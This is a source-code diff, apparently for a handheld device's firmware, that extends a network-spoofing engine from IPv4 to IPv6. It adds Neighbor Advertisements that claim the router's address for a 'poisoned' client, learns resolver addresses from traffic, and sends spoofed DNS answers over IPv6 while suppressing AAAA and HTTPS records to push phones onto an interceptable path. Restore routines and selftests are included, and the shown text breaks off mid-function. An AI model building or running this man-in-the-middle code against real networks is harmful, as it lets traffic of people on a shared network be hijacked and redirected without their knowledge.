@@ -181,6 +181,22 @@ static volatile uint32_t s_quicDropped = 0;
 static volatile uint32_t s_dotDropped = 0;
 static volatile uint32_t s_svcbSuppressed = 0;
 static volatile uint32_t s_ipv6Dropped = 0;
+// 1.6 item 1, first step: the IPv6 DNS queries the layer-2 hook drops. A
+// phone that resolves over the RA-provided IPv6 resolver never reaches the
+// IPv4 answer path (`queries=0` while `ipv6Dropped` climbs); answering it
+// needs a UDP/53 reply over IPv6 (whose UDP checksum is mandatory) from the
+// board's own link-local address, so this build records the queries.
+static volatile uint32_t s_ipv6Dns = 0;
+// Queries that were actually answered over IPv6 (the A and the suppressed
+// AAAA/SVCB/HTTPS replies below). `ipv6Dns` keeps counting every query seen, so
+// a run shows both halves: how much the client asks there and how much the
+// engine manages to answer.
+static volatile uint32_t s_ipv6Answers = 0;
+// Neighbor Advertisements sent to a poisoned client claiming the router's IPv6
+// address (1.6). Without one the client's next hop for every IPv6 packet - the
+// DNS query included - stays the real router, so the answer path below is only
+// reachable when a client happens to address this board directly.
+static volatile uint32_t s_ipv6NaSent = 0;
 
 /// True while an MITM rule set is armed and the client must be kept on the
 /// IPv4/TCP path this engine can see.
@@ -868,6 +884,10 @@ static void _poisonPair(const NetSpoofPair &p, int burst) {
     _sendArp(p.gatewayMac, s_myMac, tIp, p.gatewayMac, tIp, ARP_OP_REQUEST, burst);
 }
 
+// Built with the rest of the IPv6 frames further down (it needs the RA's
+// resolver list), used here to give the client its IPv6 next hop back.
+static void _restoreNaClaim(const NetSpoofPair &p);
+
 /// Restore the two real mappings (unicast reply + broadcast request, RFC 826).
 static void _restorePair(const NetSpoofPair &p) {
     uint8_t tIp[4], gIp[4];
@@ -875,6 +895,7 @@ static void _restorePair(const NetSpoofPair &p) {
     memcpy(tIp, &t, 4);
     memcpy(gIp, &g, 4);
 
+    _restoreNaClaim(p);
     for (int round = 0; round < 3; round++) {
         _sendArp(p.targetMac, p.gatewayMac, gIp, p.targetMac, tIp, ARP_OP_REPLY, 3);
         _sendArp(s_bcast, p.gatewayMac, gIp, s_bcast, tIp, ARP_OP_REQUEST, 2);
@@ -1393,6 +1414,62 @@ static bool _bridgeFrame(uint8_t *frame, uint16_t len, uint32_t srcIp, uint32_t 
  * straight on to the previously installed input handler, which keeps normal
  * station traffic (DHCP, our own TCP) working.
  */
+/**
+ * @brief Locate the transport header behind an IPv6 extension-header chain.
+ *
+ * A client may put a hop-by-hop, destination-options or routing header in front
+ * of its DNS query, and the hook used to require `next header == 17` at offset
+ * 40, so such a query fell through to the old drop. The chain is walked here
+ * instead, which is what makes the answer path cover the whole datagram rather
+ * than the common case.
+ *
+ * A fragmented datagram is deliberately refused: a non-first fragment carries
+ * no UDP header, and answering the first one would be answering a datagram
+ * whose checksum covers bytes this hook never saw. ESP and No-Next-Header are
+ * refused for the same reason - this engine cannot follow them.
+ *
+ * @param v6     IPv6 header
+ * @param avail  bytes available from @p v6
+ * @param next   out: the transport protocol (17 UDP, 6 TCP)
+ * @param l4     out: pointer to the transport header
+ * @param l4len  out: bytes available from @p l4
+ * @return false when the chain is malformed, fragmented or not IPv6
+ */
+static bool _ipv6L4(
+    const uint8_t *v6, size_t avail, uint8_t *next, const uint8_t **l4, size_t *l4len
+) {
+    if (!v6 || avail < 40 || (v6[0] >> 4) != 6) return false;
+    uint16_t plen = ((uint16_t)v6[4] << 8) | v6[5];
+    size_t end = 40u + plen;
+    if (end > avail) end = avail;
+    size_t off = 40;
+    uint8_t nh = v6[6];
+    for (int hops = 0; hops < 8; hops++) {
+        if (nh == 17 || nh == 6) {
+            if (off >= end) return false;
+            *next = nh;
+            *l4 = v6 + off;
+            *l4len = end - off;
+            return true;
+        }
+        if (nh == 44) return false; // fragment
+        if (nh == 50 || nh == 59) return false; // ESP / No Next Header
+        if (off + 8 > end) return false;
+        size_t hlen;
+        if (nh == 0 || nh == 43 || nh == 60) {
+            hlen = ((size_t)v6[off + 1] + 1) * 8;
+        } else if (nh == 51) {
+            hlen = ((size_t)v6[off + 1] + 2) * 4; // AH is in 4-byte units
+        } else {
+            return false; // ESP / No-Next-Header / unknown
+        }
+        if (hlen < 8 || off + hlen > end) return false;
+        nh = v6[off];
+        off += hlen;
+    }
+    return false;
+}
+
 /// EUI-64 link-local address for a MAC (fe80::<mac with ff:fe inserted>).
 static void _linkLocalFromMac(const uint8_t *mac, uint8_t out[16]) {
     memset(out, 0, 16);
@@ -1416,6 +1493,56 @@ static void _linkLocalFromMac(const uint8_t *mac, uint8_t out[16]) {
 #define NETSPOOF_RA_MAX_LEN (NETSPOOF_RA_HDR + NETSPOOF_RA_OPT * NETSPOOF_RA_MAX_DNS)
 /// Whole ethernet frame carrying the largest RA (14 eth + 40 IPv6 + RA).
 #define NETSPOOF_RA_FRAME (14 + 40 + NETSPOOF_RA_MAX_LEN)
+
+/// IPv6 addresses a poisoned client uses as its next hop, learned from what the
+/// network actually shows instead of what one option type happens to carry.
+///
+/// Three sources, because no single one covers every network:
+///  - the source address of every Router Advertisement: the router's own
+///    link-local. This is the only source that works when the client's resolver
+///    came from **stateful DHCPv6** - such an RA carries no RDNSS option at all,
+///    yet the router is still the address the client sends its DNS to;
+///  - every RDNSS option the router advertises (RFC 8106 networks);
+///  - the destination of an IPv6 DNS query a client sends. That is the resolver
+///    the client actually believes in, so a claim that landed on the wrong
+///    address converges on the next query instead of staying wrong - and it is
+///    what a DHCPv6 lease can never tell us without snooping the server's
+///    unicast reply, which this interface cannot see.
+///
+/// A resolver that lives on a *different* host and is only named by DHCPv6 is
+/// still unreachable: its address appears in no frame this board can observe
+/// until something claims it. The EUI-64 guess from the gateway MAC remains the
+/// fallback when nothing has been learned yet.
+#define NETSPOOF_CLAIM_MAX 4
+static uint8_t s_claims[NETSPOOF_CLAIM_MAX][16];
+static volatile int s_claimCount = 0;
+
+/// True for an address a Neighbor Advertisement can be sent from.
+static bool _claimUsable(const uint8_t *a) {
+    static const uint8_t zero[16] = {0};
+    if (!a) return false;
+    if (memcmp(a, zero, 16) == 0) return false;
+    if (a[0] == 0xFF) return false; // multicast: never a source
+    return true;
+}
+
+/// Add one claim address. @return true when it was new.
+static bool _claimAdd(const uint8_t *a) {
+    if (!_claimUsable(a)) return false;
+    int n = s_claimCount;
+    for (int i = 0; i < n; i++) {
+        if (memcmp(s_claims[i], a, 16) == 0) return false;
+    }
+    if (n >= NETSPOOF_CLAIM_MAX) return false;
+    memcpy(s_claims[n], a, 16);
+    s_claimCount = n + 1;
+    return true;
+}
+
+static void _claimFormat(const uint8_t *a, char *out, size_t cap) {
+    snprintf(out, cap, "%02x%02x:%02x%02x:%02x%02x:%02x%02x:%02x%02x:%02x%02x:%02x%02x:%02x%02x",
+             a[0], a[1], a[2], a[3], a[4], a[5], a[6], a[7], a[8], a[9], a[10], a[11], a[12], a[13], a[14], a[15]);
+}
 
 /// RDNSS addresses the gateway actually advertised, learned from its own RAs.
 ///
@@ -1449,8 +1576,48 @@ static void _raDnsLearn(const uint8_t *ip6, size_t avail) {
                 memcpy(s_raDns[n], addr, 16);
                 s_raDnsCount = n + 1;
             }
+            _claimAdd(addr); // an advertised resolver is a next hop too
         }
         off += len;
+    }
+}
+
+/// Learn claim addresses from one received IPv6 frame.
+///
+/// Runs on the receive path before the guard drops the frame, so it must only
+/// look at headers. RAs give the router's own address (and any RDNSS options);
+/// a client's DNS query gives the resolver it is really using. Both are what
+/// the Neighbor Advertisement below has to claim, and both are logged once so a
+/// run can be told apart from the EUI-64 fallback on the console.
+static void _ipv6ClaimLearn(const uint8_t *ip6, size_t avail) {
+    if (!ip6 || avail < 48) return;
+    if ((ip6[0] >> 4) != 6) return;
+    uint16_t plen = ((uint16_t)ip6[4] << 8) | ip6[5];
+    if (plen < 8) return;
+
+    if (ip6[6] == 58 && plen >= NETSPOOF_RA_HDR && ip6[40] == 134) {
+        bool added = _claimAdd(ip6 + 24); // RA source address = the router
+        _raDnsLearn(ip6, avail);          // and its RDNSS options
+        if (added && bruceConfig.usbDebug) {
+            char b[48];
+            _claimFormat(ip6 + 24, b, sizeof(b));
+            Serial.printf("[NETSPOOF] IPv6 claim learned %s (RA source)\n", b);
+        }
+        return;
+    }
+    uint8_t nh = 0;
+    const uint8_t *udp = nullptr;
+    size_t udpAvail = 0;
+    if (!_ipv6L4(ip6, avail, &nh, &udp, &udpAvail) || nh != 17) return;
+    if (udpAvail < 8 + 12) return;
+    uint16_t sport = ((uint16_t)udp[0] << 8) | udp[1];
+    uint16_t dport = ((uint16_t)udp[2] << 8) | udp[3];
+    if (dport != 53 || sport == 53) return;
+    const uint8_t *dst = ip6 + 24; // the resolver the client asked
+    if (_claimAdd(dst) && bruceConfig.usbDebug) {
+        char b[48];
+        _claimFormat(dst, b, sizeof(b));
+        Serial.printf("[NETSPOOF] IPv6 claim learned %s (DNS destination)\n", b);
     }
 }
 
@@ -1560,6 +1727,133 @@ static bool _sendRaRetire(const uint8_t *dstMac, const uint8_t *gwMac) {
     return _tx(frame, len);
 }
 
+/// The IPv6 addresses a poisoned client uses as its next hop.
+///
+/// The retire RA names the resolvers the router advertised (`s_raDns`), and on
+/// every network measured so far the DNS resolver *is* the router's link-local
+/// address - which is exactly the address the client sends its IPv6 to. Those
+/// are the addresses a Neighbor Advertisement has to claim. The EUI-64 guess
+/// from the gateway MAC is the fallback before any RA has been seen.
+static int _claimTargets(const uint8_t *gwMac, uint8_t out[NETSPOOF_CLAIM_MAX][16]) {
+    memset(out, 0, sizeof(uint8_t) * NETSPOOF_CLAIM_MAX * 16);
+    int n = s_claimCount;
+    if (n > NETSPOOF_CLAIM_MAX) n = NETSPOOF_CLAIM_MAX;
+    for (int i = 0; i < n; i++) memcpy(out[i], s_claims[i], 16);
+    if (n == 0) {
+        _linkLocalFromMac(gwMac, out[0]);
+        n = 1;
+    }
+    return n;
+}
+
+/**
+ * @brief Build a Neighbor Advertisement claiming @p target6 for @p optionMac.
+ *
+ * The RA path retires the router (and its RDNSS resolver) so a dual-stack
+ * client falls back to IPv4, but that advertisement is advisory: until the
+ * client acts on it every IPv6 packet - its DNS query included - goes to the
+ * real router, and the IPv6 answer path never sees a query. An unsolicited
+ * Neighbor Advertisement with the Override flag replaces the client's
+ * neighbour entry for the address the router actually holds, so the next hop
+ * becomes this board. It is the IPv6 counterpart of the gratuitous ARP
+ * `_poisonPair()` sends, and the same lesson applies: a reply alone is ignored
+ * when the entry is already REACHABLE, so the claim is repeated.
+ *
+ * Hop limit 255 is mandatory (RFC 4861 7.1.2) - a receiver drops an ND message
+ * that arrives with anything else, which is a silent failure on the wire.
+ *
+ * @param solicited   true only for an answer to a solicitation (S=1, O=0);
+ *                    both the claim and the restore are unsolicited (S=0),
+ *                    because Linux replaces a VALID entry only when Override
+ *                    is set - an S=1/O=0 "restore" is silently ignored, which
+ *                    left the phone pointed at the board after a stop
+ * @param routerFlag  true only when handing the address back to the real
+ *                    router: R=1 restores the flag the claim had to clear
+ *                    (Linux drops "router" from the entry on an R=0 NA)
+ * @return frame length, or 0 when @p cap is too small
+ */
+static uint16_t _buildNaClaim(
+    uint8_t *frame, size_t cap, const uint8_t *dstMac, const uint8_t *optionMac, const uint8_t *target6,
+    bool solicited, bool routerFlag
+) {
+    if (!frame || !dstMac || !optionMac || !target6) return 0;
+    const size_t naLen = 32; // type+code+checksum+flags+target (24) + option (8)
+    size_t total = 14 + 40 + naLen;
+    if (cap < total) return 0;
+    memset(frame, 0, total);
+    memcpy(frame, dstMac, 6);
+    memcpy(frame + 6, s_myMac, 6);
+    frame[12] = 0x86;
+    frame[13] = 0xDD;
+
+    uint8_t dst[16];
+    _linkLocalFromMac(dstMac, dst);
+
+    uint8_t *ip6 = frame + 14;
+    ip6[0] = 0x60;
+    ip6[4] = (uint8_t)(naLen >> 8);
+    ip6[5] = (uint8_t)(naLen & 0xFF);
+    ip6[6] = 58;  // ICMPv6
+    ip6[7] = 255; // hop limit for ND
+    memcpy(ip6 + 8, target6, 16);
+    memcpy(ip6 + 24, dst, 16);
+
+    uint8_t *na = ip6 + 40;
+    na[0] = 136; // Neighbor Advertisement
+    // S=1 only when answering a solicitation, O=1 for an unsolicited claim:
+    // Override is what replaces an existing entry.
+    na[4] = (uint8_t)((solicited ? 0x40 : 0x20) | (routerFlag ? 0x80 : 0x00));
+    memcpy(na + 8, target6, 16);
+    na[24] = 2; // target link-layer address
+    na[25] = 1; // 8 bytes
+    memcpy(na + 26, optionMac, 6);
+
+    uint32_t acc = 0;
+    acc = _sum16(target6, 16, acc);
+    acc = _sum16(dst, 16, acc);
+    acc += naLen;
+    acc += 58;
+    acc = _sum16(na, naLen, acc);
+    _put16(na + 2, _finish16(acc));
+    return (uint16_t)total;
+}
+
+/// Claim every next-hop address of one poisoned client for this board.
+static bool _sendNaClaim(const uint8_t *dstMac, const uint8_t *gwMac) {
+    uint8_t targets[NETSPOOF_CLAIM_MAX][16];
+    int n = _claimTargets(gwMac, targets);
+    uint8_t frame[14 + 40 + 32];
+    bool ok = false;
+    for (int i = 0; i < n; i++) {
+        uint16_t len = _buildNaClaim(frame, sizeof(frame), dstMac, s_myMac, targets[i], false, false);
+        if (len && _tx(frame, len)) ok = true;
+    }
+    if (ok) s_ipv6NaSent++;
+    return ok;
+}
+
+/// Hand the IPv6 next hop back to the real router when the attack stops.
+///
+/// The ARP restore above does this for IPv4; without the same for ND the
+/// phone's entry keeps pointing at this board and its IPv6 stays dead until
+/// the entry goes STALE again. The option carries the router's MAC while the
+/// Ethernet source stays this board's: Linux takes the address from the
+/// option, and a frame with the AP's client MAC as its radio source is what
+/// the AP is most likely to filter.
+static void _restoreNaClaim(const NetSpoofPair &p) {
+    uint8_t targets[NETSPOOF_CLAIM_MAX][16];
+    int n = _claimTargets(p.gatewayMac, targets);
+    uint8_t frame[14 + 40 + 32];
+    for (int round = 0; round < 3; round++) {
+        for (int i = 0; i < n; i++) {
+            uint16_t len =
+                _buildNaClaim(frame, sizeof(frame), p.targetMac, p.gatewayMac, targets[i], false, true);
+            if (len) _tx(frame, len);
+        }
+        vTaskDelay(pdMS_TO_TICKS(5));
+    }
+}
+
 /**
  * @brief Deterministic checks for the three hardening knobs, run from the console.
  *
@@ -1570,6 +1864,12 @@ static bool _sendRaRetire(const uint8_t *dstMac, const uint8_t *gwMac) {
  * lines and tools/tests/t55_mitm_batch.py asserts on them (and recomputes the
  * ICMPv6 checksum from the hex).
  */
+// Built further down, used by the IPv6 DNS selftest below.
+static size_t _buildUdp6Raw(
+    uint8_t *frame, size_t cap, const uint8_t *src6, const uint8_t *dst6, const uint8_t *dstMac,
+    uint16_t srcPort, uint16_t dstPort, const uint8_t *payload, size_t payloadLen
+);
+
 String netspoof_selftest() {
     String out;
 
@@ -1630,6 +1930,182 @@ String netspoof_selftest() {
     }
     out += "selftest DNS pttl=" + String(ttl) + " answer_ttl=" + String(answerTtl) +
            " len=" + String(dlen) + "\n";
+    // 1.6 item 1: the IPv6 DNS answer path, built and parsed back. The UDP
+    // checksum is mandatory over IPv6 and a wrong one is dropped without a
+    // trace at the client, so the test recomputes it from the pseudo-header.
+    {
+        uint8_t dns6[512];
+        uint8_t frame6[NETSPOOF_FRAME_MAX];
+        uint8_t src6[16], dst6[16], mac6[6] = {0x02, 0x21, 0x22, 0x23, 0x24, 0x25};
+        _linkLocalFromMac(gw, src6);
+        _linkLocalFromMac(victim, dst6);
+        size_t d6 =
+            wifi_build_dns_response(dns6, sizeof(dns6), 0x4321, "selftest.invalid", "192.0.2.7", ttl);
+        size_t f6 = _buildUdp6Raw(frame6, sizeof(frame6), src6, dst6, mac6, 53, 5353, dns6, d6);
+        int v6ok = 0, udp6ok = 0, ck6ok = 0, addr6ok = 0;
+        uint16_t ulen6 = 0;
+        if (f6 >= 14 + 40 + 8) {
+            const uint8_t *ip6 = frame6 + 14;
+            v6ok = (ip6[0] >> 4) == 6;
+            udp6ok = ip6[6] == 17;
+            ulen6 = ((uint16_t)ip6[4] << 8) | ip6[5];
+            addr6ok = memcmp(ip6 + 8, src6, 16) == 0 && memcmp(ip6 + 24, dst6, 16) == 0;
+            uint32_t a6 = 0;
+            a6 = _sum16(ip6 + 8, 16, a6);
+            a6 = _sum16(ip6 + 24, 16, a6);
+            a6 += ulen6;
+            a6 += 17;
+            a6 = _sum16(ip6 + 40, ulen6, a6);
+            // _finish16() returns the ones-complement of the folded sum, so a
+            // datagram that already carries the right checksum folds to 0.
+            ck6ok = _finish16(a6) == 0;
+        }
+        out += "selftest IPv6DNS len=" + String(f6) + " v6=" + String(v6ok) + " udp=" +
+               String(udp6ok) + " addr=" + String(addr6ok) + " cksum=" + String(ck6ok) + " hex=";
+        for (size_t i = 0; i < f6 && i < 120; i++) {
+            char b[3];
+            snprintf(b, sizeof(b), "%02x", frame6[i]);
+            out += b;
+        }
+        out += "\n";
+    }
+    // The ND claim that makes the answer path above reachable on a real
+    // client: parsed back here for the target address, the link-layer option
+    // and the mandatory IPv6 checksum.
+    {
+        uint8_t naFrame[14 + 40 + 32];
+        uint8_t target6[16];
+        _linkLocalFromMac(gw, target6);
+        uint16_t naLen = _buildNaClaim(naFrame, sizeof(naFrame), victim, s_myMac, target6, false, false);
+        int typeOk = 0, targetOk = 0, optOk = 0, naCk = 0;
+        if (naLen >= 14 + 40 + 32) {
+            const uint8_t *ip6 = naFrame + 14;
+            const uint8_t *na = ip6 + 40;
+            typeOk = ip6[6] == 58 && ip6[7] == 255 && na[0] == 136;
+            targetOk = memcmp(ip6 + 8, target6, 16) == 0 && memcmp(na + 8, target6, 16) == 0;
+            optOk = na[24] == 2 && na[25] == 1 && memcmp(na + 26, s_myMac, 6) == 0;
+            uint32_t a = 0;
+            a = _sum16(ip6 + 8, 16, a);
+            a = _sum16(ip6 + 24, 16, a);
+            a += 32; // ICMPv6 payload length
+            a += 58; // next header
+            a = _sum16(na, 32, a);
+            naCk = _finish16(a) == 0;
+        }
+        out += "selftest ND len=" + String(naLen) + " type=" + String(typeOk) +
+               " target=" + String(targetOk) + " opt=" + String(optOk) + " cksum=" +
+               String(naCk) + " hex=";
+        for (uint16_t i = 0; i < naLen && i < 120; i++) {
+            char b[3];
+            snprintf(b, sizeof(b), "%02x", naFrame[i]);
+            out += b;
+        }
+        out += "\n";
+    }
+    // The extension-header walk: one hop-by-hop header in front of a real DNS
+    // question must be followed, and a fragment header must be refused. Both
+    // frames are printed as hex, so a host-side driver walks the chain itself
+    // instead of trusting the offsets reported here.
+    {
+        static const uint8_t qClientMac[6] = {0x02, 0x11, 0x22, 0x33, 0x44, 0x55};
+        static const uint8_t qServerMac[6] = {0x02, 0xAA, 0xBB, 0xCC, 0xDD, 0xEE};
+
+        uint8_t dnsq[12 + 32];
+        memset(dnsq, 0, sizeof(dnsq));
+        dnsq[0] = 0x12; // txid
+        dnsq[1] = 0x34;
+        dnsq[2] = 0x01; // RD
+        dnsq[4] = 0x00; // QDCOUNT 1
+        dnsq[5] = 0x01;
+        size_t dq = 12;
+        dnsq[dq++] = 8;
+        memcpy(dnsq + dq, "selftest", 8);
+        dq += 8;
+        dnsq[dq++] = 7;
+        memcpy(dnsq + dq, "invalid", 7);
+        dq += 7;
+        dnsq[dq++] = 0;
+        dnsq[dq++] = 0x00; // QTYPE A
+        dnsq[dq++] = 0x01;
+        dnsq[dq++] = 0x00; // QCLASS IN
+        dnsq[dq++] = 0x01;
+
+        uint8_t ext[14 + 40 + 8 + 8 + sizeof(dnsq)];
+        memset(ext, 0, sizeof(ext));
+        size_t extLen = 14 + 40 + 8 + 8 + dq;
+        memcpy(ext, qServerMac, 6);     // eth dst: the resolver being asked
+        memcpy(ext + 6, qClientMac, 6); // eth src: the client
+        ext[12] = 0x86;
+        ext[13] = 0xDD;
+        uint8_t *e6 = ext + 14;
+        e6[0] = 0x60;
+        uint16_t xplen = (uint16_t)(8 + 8 + dq); // hop-by-hop + UDP + question
+        e6[4] = (uint8_t)(xplen >> 8);
+        e6[5] = (uint8_t)(xplen & 0xFF);
+        e6[6] = 0;   // next header: hop-by-hop
+        e6[7] = 64;  // hop limit
+        _linkLocalFromMac(qClientMac, e6 + 8);
+        _linkLocalFromMac(qServerMac, e6 + 24);
+        e6[40] = 17; // next header behind the hop-by-hop header
+        e6[41] = 0;  // header length 0 -> 8 bytes
+        uint8_t *xudp = e6 + 48;
+        xudp[0] = 0x04;
+        xudp[1] = 0xD2; // source port 1234
+        xudp[2] = 0x00;
+        xudp[3] = 53; // destination port 53
+        uint16_t xulen = (uint16_t)(8 + dq);
+        xudp[4] = (uint8_t)(xulen >> 8);
+        xudp[5] = (uint8_t)(xulen & 0xFF);
+        memcpy(xudp + 8, dnsq, dq);
+        // The query's UDP checksum stays zero: this frame only exercises the
+        // walk and is never transmitted, so t57 does not assert one on it.
+
+        uint8_t xnext = 0;
+        const uint8_t *xl4 = nullptr;
+        size_t xlen = 0;
+        bool xok = _ipv6L4(e6, extLen - 14, &xnext, &xl4, &xlen);
+        int xoff = xok ? (int)(xl4 - e6) : -1;
+        int xport = (xok && xlen >= 8) ? (int)((xl4[2] << 8) | xl4[3]) : -1;
+        char xname[80] = {0};
+        uint16_t xtxid = 0, xqtype = 0, xqclass = 0;
+        bool xq = xok && xnext == 17 && xlen >= 8 + 12 &&
+                  _dnsQuestion(xl4 + 8, xlen - 8, &xtxid, xname, sizeof(xname), &xqtype, &xqclass);
+
+        uint8_t frag[14 + 40 + 8 + 8];
+        memset(frag, 0, sizeof(frag));
+        uint8_t *f6 = frag + 14;
+        f6[0] = 0x60;
+        f6[5] = 16;
+        f6[6] = 44; // fragment header: refused by design
+        f6[40] = 17;
+        bool fragRefused = !_ipv6L4(f6, sizeof(frag) - 14, &xnext, &xl4, &xlen);
+
+        out += "selftest IPv6EXT hbh=" + String(xoff) + " port=" + String(xport) +
+               " frag=" + String(fragRefused ? 1 : 0) + " q=" +
+               String(xq ? xname : "-") + " qt=" + String(xq ? (int)xqtype : -1) + " hex=";
+        for (size_t i = 0; i < extLen; i++) {
+            char hb[3];
+            snprintf(hb, sizeof(hb), "%02x", ext[i]);
+            out += hb;
+        }
+        out += " fraghex=";
+        for (size_t i = 0; i < sizeof(frag); i++) {
+            char hb[3];
+            snprintf(hb, sizeof(hb), "%02x", frag[i]);
+            out += hb;
+        }
+        out += "\n";
+    }
+    // What the Neighbor Advertisement will claim: 0 means the EUI-64 fallback.
+    out += "selftest claims n=" + String(s_claimCount);
+    if (s_claimCount > 0) {
+        char cb[48];
+        _claimFormat(s_claims[0], cb, sizeof(cb));
+        out += " first=" + String(cb);
+    } else {
+        out += " first=-";
+    }
+    out += "\n";
     return out;
 }
 
@@ -1731,6 +2207,251 @@ static void _observeFrame(
     const uint8_t *frame, uint16_t total, uint8_t ihl, uint8_t proto, uint32_t srcIp, uint32_t dstIp
 );
 
+/// 1.6 item 1, first step: note a DNS query that arrives over IPv6.
+///
+/// Counts every one (`ipv6Dns` in `htmlint status`) and prints the first eight
+/// distinct name/type pairs on the console, so the IPv6 answer path can be built
+/// against what a dual-stack client actually asks for instead of a guess.
+static void _ipv6DnsNote(const uint8_t *v6, size_t avail) {
+    struct IPv6Note {
+        char name[48];
+        uint16_t type;
+    };
+    static IPv6Note seen[8];
+    static size_t seenCount = 0;
+    if (avail < 48) return;
+    if ((v6[0] >> 4) != 6) return;
+    if (v6[6] != 17) return; // UDP only
+    const uint8_t *udp = v6 + 40;
+    const uint16_t sport = (uint16_t)((udp[0] << 8) | udp[1]);
+    const uint16_t dport = (uint16_t)((udp[2] << 8) | udp[3]);
+    const uint16_t udpLen = (uint16_t)((udp[4] << 8) | udp[5]);
+    if (sport == 53 || dport != 53 || udpLen < 20) return;
+    if ((size_t)udpLen - 8 > avail - 48) return;
+    uint16_t txid = 0, qtype = 0, qclass = 0;
+    char name[48];
+    if (!_dnsQuestion(udp + 8, (size_t)(udpLen - 8), &txid, name, sizeof(name), &qtype, &qclass)) {
+        return;
+    }
+    s_ipv6Dns++;
+    for (size_t i = 0; i < seenCount; i++) {
+        if (seen[i].type == qtype && strcmp(seen[i].name, name) == 0) return;
+    }
+    if (seenCount >= 8) return;
+    snprintf(seen[seenCount].name, sizeof(seen[seenCount].name), "%s", name);
+    seen[seenCount].type = qtype;
+    seenCount++;
+    Serial.printf("[NETSPOOF] IPv6 DNS %s type=%u (recorded, not answered)\n", name, (unsigned)qtype);
+}
+
+// -- IPv6 DNS answers (1.6 item 1) -----------------------------------------
+//
+// A dual-stack client whose resolver comes from an RDNSS advertisement or from
+// DHCPv6 asks its A and AAAA questions over IPv6. Those queries used to be
+// counted and dropped (`ipv6Dns` climbing while the IPv4 path saw `queries=0`),
+// so a phone on such a network never reached a rule at all. The answer below is
+// the same DNS payload the IPv4 path builds, carried in a UDP/53 datagram over
+// IPv6 from the address the client sent the query to - the only source address
+// it will accept an answer from.
+
+/// Lay out one Ethernet/IPv6/UDP frame. Returns its length, 0 on overflow.
+///
+/// The UDP checksum is mandatory over IPv6: a zero checksum means "no checksum"
+/// in IPv4, and a receiver rejects a UDP/53 datagram that carries one. It is
+/// computed over the IPv6 pseudo-header (source, destination, 32-bit
+/// upper-layer length, next header) plus the whole UDP datagram.
+static size_t _buildUdp6Raw(
+    uint8_t *frame, size_t cap, const uint8_t *src6, const uint8_t *dst6, const uint8_t *dstMac,
+    uint16_t srcPort, uint16_t dstPort, const uint8_t *payload, size_t payloadLen
+) {
+    if (!frame || !src6 || !dst6 || !dstMac) return 0;
+    size_t l4Len = 8 + payloadLen;
+    size_t total = 14 + 40 + l4Len;
+    if (l4Len > 0xFFFF || total > cap) return 0;
+
+    memset(frame, 0, 54);
+    memcpy(frame, dstMac, 6);
+    memcpy(frame + 6, s_myMac, 6);
+    _put16(frame + 12, 0x86DD);
+
+    uint8_t *ip6 = frame + 14;
+    ip6[0] = 0x60; // version 6, no traffic class, no flow label
+    _put16(ip6 + 4, (uint16_t)l4Len);
+    ip6[6] = 17; // UDP
+    ip6[7] = 64; // hop limit
+    memcpy(ip6 + 8, src6, 16);
+    memcpy(ip6 + 24, dst6, 16);
+
+    uint8_t *udp = ip6 + 40;
+    _put16(udp, srcPort);
+    _put16(udp + 2, dstPort);
+    _put16(udp + 4, (uint16_t)l4Len);
+    _put16(udp + 6, 0);
+    if (payloadLen) memcpy(udp + 8, payload, payloadLen);
+
+    uint32_t acc = 0;
+    acc = _sum16(src6, 16, acc);
+    acc = _sum16(dst6, 16, acc);
+    acc += (uint32_t)l4Len;
+    acc += 17;
+    acc = _sum16(udp, l4Len, acc);
+    uint16_t sum = _finish16(acc);
+    _put16(udp + 6, sum == 0 ? 0xFFFF : sum);
+    return total;
+}
+
+/// Put one IPv6/UDP datagram on the station link.
+static bool _txUdp6Raw(
+    const uint8_t *src6, const uint8_t *dst6, const uint8_t *dstMac, uint16_t srcPort,
+    uint16_t dstPort, const uint8_t *payload, size_t payloadLen
+) {
+    size_t total = _buildUdp6Raw(
+        s_txFrame, sizeof(s_txFrame), src6, dst6, dstMac, srcPort, dstPort, payload, payloadLen
+    );
+    return total && _tx(s_txFrame, total);
+}
+
+/**
+ * @brief Answer one DNS query that arrived over IPv6.
+ *
+ * Runs in the receive hook and mirrors the IPv4 answer rules: AAAA/SVCB/HTTPS
+ * get an empty NOERROR while a guard is armed (the client must fall back to the
+ * IPv4/TCP path this engine can see), and an A query gets the same pinned or
+ * TLS-endpoint answer the IPv4 path gives - delivered over IPv6, which is what
+ * makes a phone whose resolver is IPv6-only useful again.
+ *
+ * @return true when the frame was consumed (an answer was sent), false to let
+ *         the caller keep its old behaviour (record and/or drop, or bridge)
+ */
+static bool _handleIpv6Dns(const uint8_t *frame, size_t total) {
+    if (!_mitmFallbackGuard()) return false; // recon / passthrough: leave IPv6 alone
+    if (!frame || total < 14 + 40 + 8 + 12) return false;
+    const uint8_t *v6 = frame + 14;
+    if ((v6[0] >> 4) != 6) return false;
+    // Walk the extension-header chain: a query behind a hop-by-hop header is a
+    // normal datagram, not a malformed one, and it used to fall to the drop.
+    uint8_t nh = 0;
+    const uint8_t *udp = nullptr;
+    size_t udpAvail = 0;
+    if (!_ipv6L4(v6, total - 14, &nh, &udp, &udpAvail) || nh != 17) return false;
+    if (udpAvail < 8 + 12) return false;
+
+    uint16_t sport = ((uint16_t)udp[0] << 8) | udp[1];
+    uint16_t dport = ((uint16_t)udp[2] << 8) | udp[3];
+    uint16_t ulen = ((uint16_t)udp[4] << 8) | udp[5];
+    if (dport != 53 || sport == 53) return false; // only queries, never answers
+    if (ulen < 8 + 12 || ulen > udpAvail) return false;
+
+    const uint8_t *q = udp + 8;
+    size_t qlen = (size_t)ulen - 8;
+    uint16_t txid = 0, qtype = 0, qclass = 0;
+    char name[80];
+    if (!_dnsQuestion(q, qlen, &txid, name, sizeof(name), &qtype, &qclass)) return false;
+    // End of the question section, walked here because _dnsQuestionEnd() is
+    // defined further down the file than this hook.
+    size_t qEnd = 12;
+    while (qEnd < qlen && q[qEnd] != 0 && qEnd < 300) qEnd += (size_t)q[qEnd] + 1;
+    qEnd += 1 + 4; // root label, qtype, qclass
+    if (qEnd > qlen) return false;
+
+    s_ipv6Dns++; // counted here; the note below only sees what this leaves
+
+    // Reply from the resolver the client asked, to the client's own address.
+    const uint8_t *client6 = v6 + 8;
+    const uint8_t *resolver6 = v6 + 24;
+    const uint8_t *clientMac = frame + 6;
+    // The resolver this client really uses is now known from its own packet, so
+    // the claim keeps working even when the RA never named it (stateful DHCPv6).
+    _claimAdd(resolver6);
+
+    if (qtype == 28 || qtype == 64 || qtype == 65) {
+        uint8_t *d = s_l4;
+        if (qEnd > sizeof(s_l4)) return false;
+        memcpy(d, q, qEnd);
+        d[2] = 0x81; // QR=1, RD=1
